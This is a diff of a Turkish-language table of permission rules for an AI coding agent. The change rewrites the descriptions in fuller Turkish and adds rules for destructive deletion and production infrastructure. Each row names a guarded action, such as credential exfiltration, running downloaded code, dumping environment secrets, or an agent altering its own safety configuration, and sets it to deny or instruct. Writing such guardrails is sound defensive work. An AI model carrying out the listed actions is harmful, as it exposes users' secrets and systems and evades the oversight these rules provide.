-| `git-history-rewrite` | deny | evet | Shared git history'yi rewrite'emek veya discard'emek. |
-| `push-to-protected-branch` | instruct | evet | Protected branch'e directly push'lamak. |
-| `commit-on-protected-branch` | instruct | evet | Protected branch'de directly commit'lemek. |
-| `secret-exposure` | deny | evet | Credential'ları okumak veya kopyalamak. |
-| `credential-exfiltration` | deny | hayır | Secret'lar veya private file'ları machine'ten dışarıya göndermek. |
-| `remote-code-execution` | deny | evet | İnternetten indirilen code'u çalıştırmak. |
-| `privilege-escalation` | deny | evet | Elevated privilege'larla çalıştırmak. |
-| `database-destruction` | deny | evet | Database data'sını destroy'lemek veya mass-modify'lemek. |
-| `read-outside-workspace` | instruct | evet | Proje dışındaki file'ları okumak. |
-| `agent-config-tampering` | deny | hayır | Agent'ın kendi safety configuration'ını değiştirmek. |
-| `system-modification` | instruct | evet | System'ı proje dışında değiştirmek. |
-| `env-secrets-dump` | instruct | evet | Environment secret'larını print'lemek. |
-| `external-destructive-action` | deny | evet | External tool aracılığıyla irreversible action. |
-| `external-data-egress` | instruct | evet | Private data'yı external tool'a göndermek. |
+| `destructive-deletion` | deny | evet | Yeniden oluşturulamayan verileri kalıcı olarak silmek. |
+| `production-infra-change` | deny | evet | Canlı altyapıyı değiştirmek. |
+| `git-history-rewrite` | deny | evet | Paylaşılan git geçmişini yeniden yazma veya bırakma. |
+| `push-to-protected-branch` | instruct | evet | Korunan dala doğrudan itme. |
+| `commit-on-protected-branch` | instruct | evet | Korunan dal üzerine doğrudan işleme. |
+| `secret-exposure` | deny | evet | Kimlik bilgilerini okuma veya kopyalama. |
+| `credential-exfiltration` | deny | hayır | Gizli bilgileri veya özel dosyaları makineden gönderme. |
+| `remote-code-execution` | deny | evet | İnternetten indirilen kodu çalıştırma. |
+| `privilege-escalation` | deny | evet | Yükseltilmiş ayrıcalıklarla çalıştırma. |
+| `database-destruction` | deny | evet | Veritabanı verilerini yok etme veya toplu değiştirme. |
+| `read-outside-workspace` | instruct | evet | Proje dışındaki dosyaları okuma. |
+| `agent-config-tampering` | deny | hayır | Aracının kendi güvenlik yapılandırmasını değiştirme. |
+| `system-modification` | instruct | evet | Proje dışında sistemi değiştirmek. |
+| `env-secrets-dump` | instruct | evet | Ortam gizli bilgilerini yazdırma. |
+| `external-destructive-action` | deny | evet | Harici araç aracılığıyla geri döndürülemez işlem. |
+| `external-data-egress` | instruct | evet | Özel veri gönderme harici araca. |
